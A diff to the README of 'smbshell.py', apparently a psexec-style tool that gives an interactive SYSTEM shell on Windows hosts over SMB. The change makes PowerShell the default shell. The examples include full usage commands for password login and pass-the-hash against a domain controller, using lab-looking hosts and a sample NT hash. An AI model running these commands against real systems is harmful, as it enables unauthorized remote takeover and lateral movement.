@@ -30,17 +30,18 @@ smbshell.py SERVER -u USER -p PASSWORD [options]
 | `-d, --domain`   | domain (default: workgroup / local) |
 | `-H, --hashes LM:NT` | pass-the-hash instead of a password (`:NT` is fine) |
 | `-P, --port`     | SMB port (default 445) |
-| `-c, --command`  | process to run in the pty (default `cmd.exe`; try `powershell.exe`) |
+| `-c, --command`  | process to run in the pty (default `powershell.exe`) |
+| `--cmd`          | spawn `cmd.exe` instead of the default `powershell.exe` |
 | `--keep`         | leave the payload + service on the target (debugging) |
 
 ### Examples
 
 ```bash
-# interactive SYSTEM cmd.exe
+# interactive SYSTEM PowerShell (default, with PSReadLine syntax highlighting)
 smbshell.py 192.168.56.106 -u olivier -p betterpassword
 
-# interactive PowerShell (with PSReadLine syntax highlighting)
-smbshell.py 192.168.56.106 -u olivier -p betterpassword -c powershell.exe
+# interactive cmd.exe instead
+smbshell.py 192.168.56.106 -u olivier -p betterpassword --cmd
 
 # pass-the-hash against a domain host
 smbshell.py dc01.lab.local -u Administrator -d LAB -H :fc525c9683e8fe067095ba2ddc971889
